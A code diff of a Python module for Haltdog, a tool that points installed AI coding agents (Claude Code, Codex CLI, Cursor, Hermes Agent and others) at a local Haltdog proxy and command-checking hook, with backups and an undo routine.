@@ -1,14 +1,22 @@
 """Point the AI agents installed on this computer at Haltdog, so nobody has to edit their settings by hand.
 
 Each change is small, made only when the tool is installed, and written down (with a copy of the file it
-changed) so `haltdog setup --undo` puts everything back:
+changed) so `haltdog setup --undo` puts everything back. A tool that already used another address (a company's
+gateway, GLM, Kimi) keeps it: Haltdog sends its calls on to there (upstreams.py). Behind a company's proxy each
+tool is also told to reach Haltdog directly (NO_PROXY): the proxy can't reach this computer.
 
-* Claude Code: ``~/.claude/settings.json``: ``env.ANTHROPIC_BASE_URL`` and the ``haltdog hook`` PreToolUse hook.
-* Codex CLI: ``~/.codex/config.toml``: ``openai_base_url``.
+* Claude Code: ``~/.claude/settings.json``: ``env.ANTHROPIC_BASE_URL`` and the ``haltdog hook`` PreToolUse hook; and
+  ``env.ANTHROPIC_DEFAULT_HAIKU_MODEL``, without which its small background work moves to the main model.
+* Codex CLI: ``~/.codex/config.toml``: ``openai_base_url``, and ``base_url`` of the providers set up there;
+  ``~/.codex/.env`` for NO_PROXY.
 * OpenClaw: ``~/.openclaw/.env``: ``ANTHROPIC_BASE_URL`` and ``OPENAI_BASE_URL`` (its gateway reads them at start).
 * Cursor: ``~/.cursor/hooks.json``: the hook for shell commands, MCP calls and files it reads.
 * GitHub Copilot CLI: ``~/.copilot/hooks/haltdog.json``: the hook.
 * Windsurf: ``~/.codeium/windsurf/hooks.json``: the hook for commands, files it reads and MCP calls (Cascade hooks).
+* CodeBuddy and WorkBuddy (Tencent): ``settings.json`` in ``~/.codebuddy`` and ``~/.workbuddy``: the hook, in Claude
+  Code's format; ``models.json`` there: the address of each model the person added with a key of their own.
+* Hermes Agent: ``~/.hermes/config.yaml``: ``model.base_url``, when it names one. Its shell hooks ask the person to
+  approve each program, so Haltdog doesn't add itself there.
 
 Cline is not wired: its hooks are executable files whose input fields are not published in a form Haltdog can
 rely on, and its provider address lives in VS Code's own storage. Point Cline's "Base URL" at Haltdog by hand.
@@ -24,14 +32,26 @@ import shlex
 import shutil
 import sys
 import time
+import tomllib
 from dataclasses import dataclass
 from pathlib import Path
 from typing import Any
-from urllib.parse import quote
+from urllib.parse import quote, urlsplit
 
-from . import brand
+from . import brand, net, upstreams
+from .lan import lan_addresses
 
 MANIFEST = "wired.json"
+SMALL_VAR = "ANTHROPIC_DEFAULT_HAIKU_MODEL"
+SMALL_CLAUDE = "claude-haiku-5-5"  # what Claude Code uses for it by itself (its docs, model-config, 2026-12-25)
+DIRECT_FILE = "claude-direct.json"  # settings for one Claude Code session that talks to Anthropic directly
+ANTHROPIC = "https://api.anthropic.com"
+BUDDIES = {"codebuddy": ("CodeBuddy", ".codebuddy"), "workbuddy": ("WorkBuddy", ".workbuddy")}
+BUDDY_NAMES = tuple(name for name, _ in BUDDIES.values())
+# Hermes takes no other address for these than their own (it ignores model.base_url, or signs in by itself)
+_HERMES_FIXED = {"openrouter", "nous", "openai-codex", "xai-oauth", "copilot", "bedrock", "vertex"}
+AUTO_FILE = "auto-connect.json"  # the agent tools discover.py has already tried to connect by itself
+THROUGH, COMMANDS = "through", "commands"  # Claude Code: all of it through Haltdog, or only its commands checked
 
 
 @dataclass
@@ -42,6 +62,9 @@ class Change:
     backup: str | None  # a copy of the file before the change; None when the file is new
     sha: str | None = None  # of the text Haltdog wrote: a file that differs later was changed by someone else
     base: str | None = None  # the Haltdog address written into it
+    also: dict[str, str] | None = None  # other variables written into it (NO_PROXY, the Haiku model)
+    extra: bool = False  # a second file of the tool, without its address
+    mode: str | None = None  # THROUGH or COMMANDS, what Claude Code was connected for
 
 
 def _sha(text: str) -> str:
@@ -66,6 +89,9 @@ def detect(home: Path) -> list[str]:
                          ("cursor", ".cursor"), ("copilot", ".copilot"), ("windsurf", ".codeium/windsurf")):
         if (home / folder).is_dir():
             found.append(tool)
+    found += [slug for slug, (_, folder) in BUDDIES.items() if (home / folder).is_dir()]
+    if (home / ".hermes" / "config.yaml").is_file():
+        found.append("hermes")
     if (home / ".ollama").is_dir() or shutil.which("ollama"):
         found.append("ollama")
     return found
@@ -88,14 +114,23 @@ def _windsurf_hook(command: str) -> dict[str, Any]:
 
 
 class Wiring:
-    def __init__(self, home: Path, data_dir: Path, base_url: str, *, machine: str = "") -> None:
+    def __init__(self, home: Path, data_dir: Path, base_url: str, *, machine: str = "",
+                 providers: dict[str, Any] | None = None) -> None:
+        from .config import DEFAULT_PROVIDERS
+
         self.home = home
         self.data_dir = data_dir
         self.base = base_url.rstrip("/")
         self.machine = machine
+        self.here = urlsplit(self.base).hostname in upstreams.LOOPBACK  # not `join`: Haltdog runs on this computer
+        self.configured = {**DEFAULT_PROVIDERS, **(providers or {})}
+        self.bases = _bases(data_dir) | {self.base}
         self.stamp = time.strftime("%Y%m%d-%H%M%S")
         self.changes: list[Change] = []
         self.notes: list[str] = []
+        self.tips: list[str] = []  # good to know about what was connected; nothing is wrong
+        self.auto = False  # nobody asked for this run: what the person took out of Haltdog's way stays out
+        self.mode: str | None = None  # THROUGH or COMMANDS, chosen for Claude Code now; None keeps the choice made before
 
     # ------------------------------------------------------------------ helpers
     def _backup(self, path: Path) -> str | None:
@@ -110,9 +145,10 @@ class Wiring:
         shutil.copy2(path, dest)
         return str(dest)
 
-    def _write(self, tool: str, path: Path, text: str, what: str) -> None:
+    def _write(self, tool: str, path: Path, text: str, what: str, *, also: dict[str, str] | None = None,
+               extra: bool = False, mode: str | None = None) -> None:
         old = path.read_text(encoding="utf-8") if path.exists() else None
-        if old == text:
+        if old == text and mode in (None, claude_mode(self.data_dir, path)):
             return
         backup = self._backup(path)
         path.parent.mkdir(parents=True, exist_ok=True)
@@ -121,7 +157,7 @@ class Wiring:
         if path.exists():
             shutil.copymode(path, tmp)
         os.replace(tmp, path)
-        self.changes.append(Change(tool, str(path), what, backup, _sha(text), self.base))
+        self.changes.append(Change(tool, str(path), what, backup, _sha(text), self.base, also or None, extra, mode))
 
     def _json(self, path: Path) -> dict[str, Any] | None:
         if not path.exists():
@@ -137,6 +173,81 @@ class Wiring:
         """The address an agent uses; tools that cannot send a header carry their name in it."""
         return f"{self.base}/as/{quote(agent, safe='')}{route}" if agent else f"{self.base}{route}"
 
+    @property
+    def providers(self) -> dict[str, Any]:
+        return {**self.configured, **upstreams.load(self.data_dir)}
+
+    def _enters(self, url: str) -> str | None:
+        """The route of an address that already goes to Haltdog ("/anthropic"), else None."""
+        parts = urlsplit(url)
+        same = self.here and bool(parts.hostname) and parts.port == urlsplit(self.base).port and (
+            parts.hostname in upstreams.LOOPBACK or parts.hostname in lan_addresses())
+        if not same and not _ours_url(url, self.bases):  # kept as an address of its own, it would call itself
+            return None
+        return re.sub(r"^/as/[^/]+(?:/project/[^/]+)?", "", parts.path.rstrip("/")) or "/"
+
+    def _route(self, tool: str, now: str | None, protocol: str, default: str) -> str | None:
+        """Where the tool's calls enter Haltdog so that they go on to the address it uses ``now``: ``default``, the
+        model maker's own, unless it was pointed elsewhere. None when they can't be sent on to there; the tool is
+        then left as it is, and a note says why."""
+        now = (now or "").strip()
+        try:
+            already = self._enters(now)
+        except ValueError:
+            already = None
+        if already is not None:
+            return already if already.split("/")[1] in self.providers else default
+        if not now:
+            return default
+        if upstreams.keepable(now):
+            if self.here:
+                return upstreams.keep(self.data_dir, now, protocol, self.providers)
+            route = upstreams.find(now, protocol, self.configured)
+            if route:
+                return route
+            where = f"add {now} under `providers` in haltdog.yaml on that computer and point {tool} at it"
+        else:
+            where = "add its address under `providers` in haltdog.yaml and point the tool at it"
+        self.notes.append(f"{tool} was left as it is: it uses its own address, which {brand.NAME} can't take over by "
+                          f"itself. To send it through {brand.NAME}, {where}.")
+        return None
+
+    def _no_proxy(self, own: dict[str, Any]) -> dict[str, str]:
+        """The NO_PROXY a tool needs to reach Haltdog and not a company's proxy; empty when it is fine as it is."""
+        value = net.no_proxy_for(self.base, os.environ, {k: str(v) for k, v in own.items() if v})
+        return {"NO_PROXY": value} if value else {}
+
+    def small_model(self, env: dict[str, Any]) -> dict[str, str]:
+        """Claude Code signed in with a claude.ai plan and sent anywhere but api.anthropic.com runs its small background
+        work (session titles, reading a web page for an answer) on the main model, which uses up the plan many times
+        faster. Naming the Haiku model keeps it where it was. A model the person named is left alone."""
+        mine = _wrote(self.data_dir, self.home / ".claude" / "settings.json").get(SMALL_VAR, set())
+        named, older = (env.get(v) or shell_value(v, self.home) for v in (SMALL_VAR, "ANTHROPIC_SMALL_FAST_MODEL"))
+        if older or (named and named not in mine) or _cloud(env) or not self.to_anthropic(env.get("ANTHROPIC_BASE_URL")):
+            return {}
+        return {SMALL_VAR: SMALL_CLAUDE}
+
+    def to_anthropic(self, url: Any) -> bool:
+        """Whether calls to this Haltdog address go on to Anthropic itself."""
+        route = self._enters(str(url or "")) or ""
+        p = self.providers.get(route.split("/")[1]) if route.count("/") else None
+        return p is not None and urlsplit(p.base_url).netloc == urlsplit(ANTHROPIC).netloc
+
+    def _direct_session(self) -> None:
+        """Remote Control works only in a session that talks to Anthropic directly: a settings file for starting one."""
+        path = self.data_dir / DIRECT_FILE
+        self.data_dir.mkdir(parents=True, exist_ok=True)
+        _atomic_write(path, json.dumps({"env": {"ANTHROPIC_BASE_URL": ANTHROPIC}}, indent=2) + "\n")
+        self.tips.append(f"Claude Code's Remote Control works only in a session that talks to Anthropic directly. To "
+                         f"start one: {direct_command(self.data_dir)}. Its commands are still checked; budgets and "
+                         f"loop stops don't cover it. For every session: turn off \"Model calls too\" for Claude Code "
+                         f"on the dashboard's Connect page.")
+
+    def _onward(self, route: str, default: str) -> str:
+        """" and on to open.bigmodel.cn, as before" for a route that keeps the tool's own address."""
+        p = self.providers.get(route.split("/")[1]) if route != default else None
+        return f" and on to {urlsplit(p.base_url).netloc}, as before" if p else ""
+
     # ------------------------------------------------------------------ tools
     def claude_code(self) -> None:
         path = self.home / ".claude" / "settings.json"
@@ -147,40 +258,91 @@ class Wiring:
         if env is None:
             self.notes.append(f"{path}: 'env' is not a mapping, so it was left as it is.")
             return
-        env["ANTHROPIC_BASE_URL"] = self.url("/anthropic")
+        if (self.mode or claude_mode(self.data_dir, path)) == COMMANDS:
+            self._claude_commands(path, data)
+            return
+        now = env.get("ANTHROPIC_BASE_URL") or shell_value("ANTHROPIC_BASE_URL", self.home)
+        route = self._route("Claude Code", now, "anthropic", "/anthropic")
+        if route is None:
+            return
+        env["ANTHROPIC_BASE_URL"] = self.url(route)
+        also = {**self._no_proxy(env), **self.small_model(env)}
+        env.update(also)
+        cloud = _cloud(env)
+        if cloud:
+            self.notes.append(f"Claude Code uses {cloud}, which {brand.NAME} does not sit in front of: its commands are "
+                              f"checked before they run, but budgets and loop stops don't cover its model calls.")
         if self.machine:
             lines = [ln for ln in str(env.get("ANTHROPIC_CUSTOM_HEADERS") or "").splitlines()
                      if ln.strip() and not ln.lower().startswith(f"{brand.HEADER_PREFIX}machine:")]
             env["ANTHROPIC_CUSTOM_HEADERS"] = "\n".join([*lines, f"{brand.HEADER_PREFIX}machine: {self.machine}"])
+        self._claude_hooks(data)
+        self._write("Claude Code", path, json.dumps(data, indent=2, ensure_ascii=False) + "\n",
+                    f"calls go through {self.base}{self._onward(route, '/anthropic')}; dangerous commands are "
+                    f"checked before they run (from the "
+                    f"next session you start: one already open keeps going direct until you restart it)", also=also,
+                    mode=THROUGH)
+        if self.to_anthropic(env["ANTHROPIC_BASE_URL"]) and not cloud and any(c.tool == "Claude Code" for c in self.changes):
+            self._direct_session()
+
+    def _claude_hooks(self, data: dict[str, Any]) -> None:
         hooks = data.setdefault("hooks", {})
         pre = hooks.setdefault("PreToolUse", []) if isinstance(hooks, dict) else None
         if isinstance(pre, list) and not _refresh_hooks(pre, hook_command()):
             pre.append({"matcher": "*", "hooks": [{"type": "command", "command": hook_command(), "timeout": 10}]})
+        add_session_start(hooks)
+
+    def _claude_commands(self, path: Path, data: dict[str, Any]) -> None:
+        """Only the hook: Claude Code's commands are checked and its model calls go where they went before Haltdog. Its
+        Remote Control works only that way."""
+        _env_out(data, _before(self.data_dir, path), self.bases, _wrote(self.data_dir, path))
+        self._claude_hooks(data)
         self._write("Claude Code", path, json.dumps(data, indent=2, ensure_ascii=False) + "\n",
-                    f"calls go through {self.base}; dangerous commands are checked before they run")
+                    f"dangerous commands are checked before they run; its model calls don't go through {brand.NAME}, as "
+                    f"you chose (from the next session you start)", mode=COMMANDS)
 
     def codex(self) -> None:
         path = self.home / ".codex" / "config.toml"
         text = path.read_text(encoding="utf-8") if path.exists() else ""
-        line = f'openai_base_url = "{self.url("/openai/v1", "Codex CLI")}"'
+        names, active = codex_addresses(text)
+        routes = {name: self._route("Codex CLI", names[name], "openai", "/openai/v1") for name in names}
+        if routes[active] is None:
+            return  # the provider it uses can't be kept, so nothing is said to be covered
+        for name, route in routes.items():
+            if name and route:
+                text = _codex_provider(text, name, self.url(route, "Codex CLI"))
+        line = f'openai_base_url = "{self.url(routes[""] or "/openai/v1", "Codex CLI")}"'
         top_end = re.search(r"^\s*\[", text, re.M)
         head, rest = (text[:top_end.start()], text[top_end.start():]) if top_end else (text, "")
         if re.search(r"^\s*openai_base_url\s*=", head, re.M):
             head = re.sub(r"^\s*openai_base_url\s*=.*$", line, head, count=1, flags=re.M)
         else:
             head = line + "\n" + head
-        self._write("Codex CLI", path, head + rest, f"calls go through {self.base}")
+        dotenv = path.with_name(".env")
+        own = dotenv.read_text(encoding="utf-8") if dotenv.exists() else ""
+        also = self._no_proxy({v: _dotenv_value(own, v) for v in _PROXY_VARS})
+        if also:  # Codex reads this file at start, over what the terminal sets
+            self._write("Codex CLI", dotenv, _dotenv_set(own, "NO_PROXY", also["NO_PROXY"]),
+                        f"reaches {self.base} directly, not by way of the proxy", also=also, extra=True)
+        self._write("Codex CLI", path, head + rest, f"calls go through {self.base}"
+                    f"{self._onward(routes[active] or '', '/openai/v1')} from the next time you start it")
 
     def openclaw(self) -> None:
         path = self.home / ".openclaw" / ".env"
         text = path.read_text(encoding="utf-8") if path.exists() else ""
-        for var, route in (("ANTHROPIC_BASE_URL", "/anthropic"), ("OPENAI_BASE_URL", "/openai/v1")):
-            value = f"{var}={self.url(route, 'OpenClaw')}"
-            if re.search(rf"^\s*(?:export\s+)?{var}\s*=", text, re.M):
-                text = re.sub(rf"^\s*(?:export\s+)?{var}\s*=.*$", value, text, count=1, flags=re.M)
-            else:
-                text = (text if not text or text.endswith("\n") else text + "\n") + value + "\n"
-        self._write("OpenClaw", path, text, f"calls go through {self.base} the next time its gateway starts")
+        onward = ""
+        for var, protocol, default in (("ANTHROPIC_BASE_URL", "anthropic", "/anthropic"),
+                                       ("OPENAI_BASE_URL", "openai", "/openai/v1")):
+            route = self._route("OpenClaw", _dotenv_value(text, var), protocol, default)
+            if route is None:
+                return
+            onward = onward or self._onward(route, default)
+            text = _dotenv_set(text, var, self.url(route, "OpenClaw"))
+        also = self._no_proxy({v: _dotenv_value(text, v) for v in _PROXY_VARS})
+        if also:
+            text = _dotenv_set(text, "NO_PROXY", also["NO_PROXY"])
+        self._write("OpenClaw", path, text, f"calls go through {self.base}{onward} the next time its gateway starts",
+                    also=also)
 
     def cursor(self) -> None:
         path = self.home / ".cursor" / "hooks.json"
@@ -219,11 +381,95 @@ class Wiring:
         data = {"version": 1, "hooks": {"preToolUse": [{"type": "command", "command": hook_command(), "timeoutSec": 10}]}}
         self._write("Copilot CLI", path, json.dumps(data, indent=2) + "\n", "tool calls are checked")
 
+    def buddy(self, slug: str) -> None:
+        """CodeBuddy or WorkBuddy: the hook, and the models the person added with their own key. The models that come with
+        them are Tencent's, reached through its own servers."""
+        tool, folder = BUDDIES[slug]
+        path = self.home / folder / "settings.json"
+        data = self._json(path)
+        if data is None:
+            return
+        hooks = data.setdefault("hooks", {})
+        pre = hooks.setdefault("PreToolUse", []) if isinstance(hooks, dict) else None
+        if not isinstance(pre, list):
+            self.notes.append(f"{path}: 'hooks' is not in the form {tool} reads, so it was left as it is.")
+            return
+        if not _refresh_hooks(pre, hook_command()):
+            pre.append({"matcher": "*", "hooks": [{"type": "command", "command": hook_command(), "timeout": 10}]})
+        routed = self.buddy_models(slug)
+        env = data.get("env") if isinstance(data.get("env"), dict) else {}
+        also = self._no_proxy(env) if routed else {}
+        if also:
+            data["env"] = {**env, **also}
+        self._write(tool, path, json.dumps(data, indent=2, ensure_ascii=False) + "\n",
+                    "dangerous commands are checked before they run" + (
+                        f"; the models you added with your own key go through {self.base}" if routed else "")
+                    + " (from the next time you open it)", also=also)
+
+    def buddy_models(self, slug: str) -> bool:
+        """Send the models the person added through Haltdog. True when at least one goes there."""
+        tool, folder = BUDDIES[slug]
+        path = self.home / folder / "models.json"
+        data = _load_json(path)
+        handled = _wrote(self.data_dir, path)
+        also: dict[str, str] = {}
+        routed = False
+        for m in _models(data):
+            url, key = m["url"], str(m.get("id") or m["url"])
+            if self._enters_safe(url):
+                routed = True
+                continue
+            if self.auto and key in handled:
+                continue
+            address, tail = _split_call(url)
+            before = len(self.notes)
+            route = self._route(tool, address, "openai", "/openai/v1")
+            if route is None:
+                if self.notes[-1] in self.notes[:before]:
+                    self.notes.pop()  # once, not for every model at that address
+                continue
+            m["url"] = self.url(route, tool) + tail
+            also[key] = url
+            routed = True
+        if also:
+            self._write(tool, path, json.dumps(data, indent=2, ensure_ascii=False) + "\n",
+                        f"{len(also)} model{'s' if len(also) != 1 else ''} you added go through {self.base}",
+                        also=also, extra=True)
+        return routed
+
+    def _enters_safe(self, url: str) -> bool:
+        try:
+            return self._enters(url) is not None
+        except ValueError:
+            return False
+
+    def hermes(self) -> None:
+        path = self.home / ".hermes" / "config.yaml"
+        text = path.read_text(encoding="utf-8")
+        provider, url = hermes_address(text)
+        if not url or provider in _HERMES_FIXED:
+            self.notes.append(f"Hermes Agent was left as it is: its settings name no address of a model service that "
+                              f"{brand.NAME} can take over. To send it through {brand.NAME}, set `base_url` under "
+                              f"`model` in {path} to its service's address, then connect it again.")
+            return
+        protocol = "anthropic" if urlsplit(url).path.rstrip("/").endswith("/anthropic") else "openai"
+        route = self._route("Hermes Agent", url, protocol, "/anthropic" if protocol == "anthropic" else "/openai/v1")
+        if route is None:
+            return
+        new = _hermes_set(text, self.url(route, "Hermes Agent"))
+        if new is None:
+            self.notes.append(f"{path} is written in a way {brand.NAME} can't change safely, so it was left as it is.")
+            return
+        self._write("Hermes Agent", path, new, f"calls go through {self.base}"
+                    f"{self._onward(route, '/openai/v1')} from the next time you start it")
+
     # ------------------------------------------------------------------ all of them
     def run(self, tools: list[str] | None = None) -> list[Change]:
         tools = detect(self.home) if tools is None else tools
         steps = {"claude-code": self.claude_code, "codex": self.codex, "openclaw": self.openclaw,
-                 "cursor": self.cursor, "copilot": self.copilot, "windsurf": self.windsurf}
+                 "cursor": self.cursor, "copilot": self.copilot, "windsurf": self.windsurf,
+                 "codebuddy": lambda: self.buddy("codebuddy"), "workbuddy": lambda: self.buddy("workbuddy"),
+                 "hermes": self.hermes}
         for tool in tools:
             step = steps.get(tool)
             if step is None:
@@ -251,13 +497,218 @@ class Wiring:
         _atomic_write(path, json.dumps(old + [c.__dict__ for c in self.changes], indent=2))
 
 
+# Claude Code set to use a cloud's own service takes no notice of ANTHROPIC_BASE_URL
+_CLOUDS = {"CLAUDE_CODE_USE_BEDROCK": "Amazon Bedrock", "CLAUDE_CODE_USE_VERTEX": "Google Cloud",
+           "CLAUDE_CODE_USE_FOUNDRY": "Microsoft Foundry"}
+_PROXY_VARS = tuple(w for v in ("HTTPS_PROXY", "HTTP_PROXY", "ALL_PROXY", "NO_PROXY") for w in (v, v.lower()))
+_PROFILES = (".zshenv", ".zprofile", ".zshrc", ".bash_profile", ".bash_login", ".profile", ".bashrc",
+             ".config/fish/config.fish")
+
+
+def _cloud(env: dict[str, Any]) -> str | None:
+    """The cloud whose own service Claude Code is set to use, if any."""
+    return next((name for var, name in _CLOUDS.items()
+                 if str(env.get(var) or os.environ.get(var) or "0").lower() not in ("0", "false", "")), None)
+
+
+def direct_command(data_dir: Path) -> str:
+    """How to start a Claude Code session that can use Remote Control."""
+    path, home = str(data_dir / DIRECT_FILE), str(Path.home())
+    if os.name == "nt":
+        path = f'"{path}"' if " " in path else path
+    elif path.startswith(home + os.sep) and shell_quote(path) == path:
+        path = "~" + path[len(home):]
+    else:
+        path = shell_quote(path)
+    return f"claude --settings {path} --remote-control"
+
+
+def _rows(data_dir: Path, file: Path | str) -> list[dict[str, Any]]:
+    """What `setup`, `join` or the dashboard did to ``file``, oldest first."""
+    try:
+        rows = json.loads((data_dir / MANIFEST).read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return []
+    return [r for r in rows if isinstance(r, dict) and r.get("file") == str(file)] if isinstance(rows, list) else []
+
+
+def claude_mode(data_dir: Path, file: Path | str) -> str:
+    """What the person last chose for Claude Code: THROUGH, or COMMANDS for its commands alone."""
+    return next((r["mode"] for r in reversed(_rows(data_dir, file)) if r.get("mode")), THROUGH)
+
+
+def _before(data_dir: Path, file: Path | str) -> dict[str, Any]:
+    """A JSON settings file as it was before Haltdog first changed it ({} when there was none)."""
+    first = next(iter(_rows(data_dir, file)), {})
+    try:
+        data = json.loads(Path(first["backup"]).read_text(encoding="utf-8")) if first.get("backup") else {}
+    except (OSError, ValueError):
+        data = {}
+    return data if isinstance(data, dict) else {}
+
+
+def _wrote(data_dir: Path, file: Path | str) -> dict[str, set[str]]:
+    """The variables besides the address that `setup` or `join` ever wrote into ``file``, with their values."""
+    return _also(_rows(data_dir, file), str(file))
+
+
+def _also(rows: list[Any], file: str) -> dict[str, set[str]]:
+    out: dict[str, set[str]] = {}
+    for r in rows:
+        if isinstance(r, dict) and r.get("file") == file and isinstance(r.get("also"), dict):
+            for var, value in r["also"].items():
+                out.setdefault(var, set()).add(value)
+    return out
+
+
+def _bases(data_dir: Path) -> set[str]:
+    """The Haltdog addresses `setup` or `join` wrote on this computer."""
+    try:
+        rows = json.loads((data_dir / MANIFEST).read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return set()
+    return {str(r["base"]).rstrip("/") for r in rows if isinstance(r, dict) and r.get("base")} \
+        if isinstance(rows, list) else set()
+
+
+def shell_value(var: str, home: Path) -> str:
+    """A variable the person's terminals set: from this terminal, else from the last line that sets it in their shell
+    profile (the dashboard's Connect button runs in no terminal). "" when it is not set or not a plain value."""
+    if os.environ.get(var):
+        return os.environ[var]
+    line = re.compile(rf"^\s*(?:export\s+|set\s+-g?x\s+|set\s+-xg\s+)?{var}[=\s]\s*(['\"]?)([^'\"\s;#]+)\1", re.M)
+    for name in reversed(_PROFILES):
+        try:
+            found = line.findall((home / name).read_text(encoding="utf-8", errors="replace"))
+        except OSError:
+            continue
+        if found:
+            return found[-1][1]
+    return ""
+
+
+def _dotenv_value(text: str, var: str) -> str:
+    m = re.search(rf"^\s*(?:export\s+)?{var}\s*=\s*['\"]?([^'\"\n]*)", text, re.M)
+    return m.group(1).strip() if m else ""
+
+
+def _dotenv_set(text: str, var: str, value: str) -> str:
+    line = f"{var}={value}"
+    if re.search(rf"^\s*(?:export\s+)?{var}\s*=", text, re.M):
+        return re.sub(rf"^\s*(?:export\s+)?{var}\s*=.*$", lambda _: line, text, count=1, flags=re.M)
+    return (text if not text or text.endswith("\n") else text + "\n") + line + "\n"
+
+
+def codex_addresses(text: str) -> tuple[dict[str, str], str]:
+    """The addresses in Codex's config.toml: {"": openai_base_url, "<name>": base_url of [model_providers.<name>]},
+    and which of them it uses. With a provider of its own (`model_provider`), Codex ignores openai_base_url."""
+    try:
+        data = tomllib.loads(text)
+    except tomllib.TOMLDecodeError:
+        data = {}
+    out = {"": str(data.get("openai_base_url") or "")}
+    tables = data.get("model_providers")
+    for name, table in tables.items() if isinstance(tables, dict) else ():
+        if isinstance(table, dict) and isinstance(table.get("base_url"), str) and table["base_url"]:
+            out[name] = table["base_url"]
+    active = data.get("model_provider")
+    return out, active if isinstance(active, str) and active in out else ""
+
+
+def _load_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return None
+
+
+def _models(data: Any) -> list[dict[str, Any]]:
+    """The entries with an address in CodeBuddy's ({"models": [...]}) or WorkBuddy's ([...]) models.json."""
+    rows = data.get("models") if isinstance(data, dict) else data
+    return [m for m in rows if isinstance(m, dict) and isinstance(m.get("url"), str) and m["url"].strip()] \
+        if isinstance(rows, list) else []
+
+
+def _split_call(url: str) -> tuple[str, str]:
+    """("https://x/v1", "/chat/completions"): CodeBuddy writes a model's whole address, WorkBuddy its base."""
+    url = url.strip().rstrip("/")
+    tail = next((t for t in ("/chat/completions", "/responses") if url.endswith(t)), "")
+    return url.removesuffix(tail), tail
+
+
+def buddy_models(path: Path) -> list[str]:
+    """The base address of each model the person added to CodeBuddy or WorkBuddy (``path``: their models.json)."""
+    return [_split_call(m["url"])[0] for m in _models(_load_json(path))]
+
+
+def hermes_address(text: str) -> tuple[str, str]:
+    """(provider, address) of the model in Hermes Agent's config.yaml, "" for what it does not name."""
+    import yaml
+
+    try:
+        data = yaml.safe_load(text)
+    except (yaml.YAMLError, ValueError, RecursionError):
+        return "", ""
+    model = data.get("model") if isinstance(data, dict) else None
+    if not isinstance(model, dict):
+        return "", ""
+    return str(model.get("provider") or "").strip().lower(), str(model.get("base_url") or "").strip()
+
+
+def _hermes_set(text: str, url: str) -> str | None:
+    """config.yaml with model.base_url set to ``url``, every other line as it was; None when that can't be done."""
+    out, inside, done = [], False, False
+    for line in text.splitlines(keepends=True):
+        if re.match(r"[^\s#]", line):
+            inside = bool(re.match(r"model\s*:\s*(?:#.*)?$", line.rstrip("\r\n")))
+        elif inside and not done and (m := re.match(r"(\s+base_url\s*:\s*)\S", line)):
+            end = "\r\n" if line.endswith("\r\n") else "\n" if line.endswith("\n") else ""
+            line, done = f'{m.group(1)}"{url}"{end}', True
+        out.append(line)
+    new = "".join(out)
+    return new if done and hermes_address(new)[1] == url else None
+
+
+def _went_to(url: str, bases: set[str], data_dir: Path | None) -> str | None:
+    """Where a Haltdog address setup wrote sends its calls, None for any other address."""
+    from .config import DEFAULT_PROVIDERS
+
+    if not _ours_url(url, bases):
+        return None
+    kept = upstreams.load(data_dir) if data_dir else {}
+    return upstreams.original(re.sub(r"^/as/[^/]+", "", urlsplit(url).path), {**DEFAULT_PROVIDERS, **kept})
+
+
+def _codex_provider(text: str, name: str, url: str | None) -> str:
+    """``text`` with base_url of [model_providers.<name>] set to ``url`` (left out when None)."""
+    out, inside = [], False
+    header = re.compile(r"\s*\[\s*model_providers\s*\.\s*(?:\"([^\"]*)\"|'([^']*)'|([\w-]+))\s*\]\s*(?:#.*)?$")
+    for line in text.splitlines(keepends=True):
+        if line.lstrip().startswith("["):
+            m = header.match(line)
+            inside = bool(m) and next(g for g in m.groups() if g is not None) == name
+        elif inside and re.match(r"\s*base_url\s*=", line):
+            if url is None:
+                continue
+            line = re.match(r"\s*", line).group(0) + f'base_url = "{url}"' + ("\n" if line.endswith("\n") else "")
+        out.append(line)
+    return "".join(out)
+
+
+def add_session_start(hooks: Any) -> None:
+    """Claude Code's hook that says, at the start of a session, when Haltdog isn't answering: its calls would fail
+    unexplained."""
+    start = hooks.setdefault("SessionStart", []) if isinstance(hooks, dict) else None
+    if isinstance(start, list) and not _refresh_hooks(start, hook_command()):
+        start.append({"hooks": [{"type": "command", "command": hook_command(), "timeout": 5}]})
+
+
 def _refresh_hooks(entries: list[Any], command: str) -> bool:
     """True when Haltdog's hook is already there; one left by an older install is pointed at this one."""
     found = False
     for entry in entries:
         for h in (entry.get("hooks") or []) if isinstance(entry, dict) else []:
-            cmd = str(h.get("command", "")) if isinstance(h, dict) else ""
-            if brand.SLUG in cmd and cmd.rstrip().endswith(" hook"):
+            if _is_our_hook(h):
                 h["command"] = command
                 if "powershell" in h:  # Windsurf on Windows
                     h["powershell"] = _windsurf_hook(command).get("powershell", command)
@@ -320,9 +771,12 @@ def undo(data_dir: Path) -> list[str]:
         return []
     first: dict[str, dict[str, Any]] = {}
     last: dict[str, dict[str, Any]] = {}
+    mixed: set[str] = set()  # files the person changed between two of Haltdog's changes: the first copy is too old
     for c in changes:  # oldest first: the first copy of a file is how it was before Haltdog
         f = c.get("file") if isinstance(c, dict) else None
         if f:
+            if f in last and last[f].get("sha") and _file_sha(c.get("backup")) not in (None, last[f]["sha"]):
+                mixed.add(f)
             first.setdefault(f, c)
             last[f] = c
     done: list[str] = []
@@ -337,10 +791,10 @@ def undo(data_dir: Path) -> list[str]:
         try:
             current = target.read_text(encoding="utf-8") if target.exists() else None
             wrote = last[f].get("sha")
-            if current is not None and wrote and _sha(current) != wrote:
+            if current is not None and wrote and (_sha(current) != wrote or f in mixed):
                 before = Path(c["backup"]).read_text(encoding="utf-8") if c.get("backup") else None
                 bases = {x.get("base") for x in changes if isinstance(x, dict) and x.get("file") == f and x.get("base")}
-                kept = _take_out(str(tool), target, current, before, bases)
+                kept = _take_out(str(tool), target, current, before, bases, data_dir, _also(changes, f))
                 if kept is None:
                     done.append(f"{tool}: {target} was changed since, so it was left as it is; take the Haltdog "
                                 "address and `haltdog hook` out of it by hand")
@@ -362,47 +816,136 @@ def undo(data_dir: Path) -> list[str]:
         except (OSError, ValueError) as exc:
             done.append(f"{tool}: could not restore {target} ({exc})")
     path.unlink(missing_ok=True)
+    for own in (DIRECT_FILE, AUTO_FILE):
+        (data_dir / own).unlink(missing_ok=True)
     return done
 
 
+def _origin(url: str) -> tuple[str, str, int | None, str] | None:
+    try:
+        parts = urlsplit(url.strip())
+        port = parts.port or {"http": 80, "https": 443}.get(parts.scheme)
+    except ValueError:
+        return None
+    if parts.scheme not in ("http", "https") or not parts.hostname or "@" in parts.netloc or "\\" in url:
+        return None
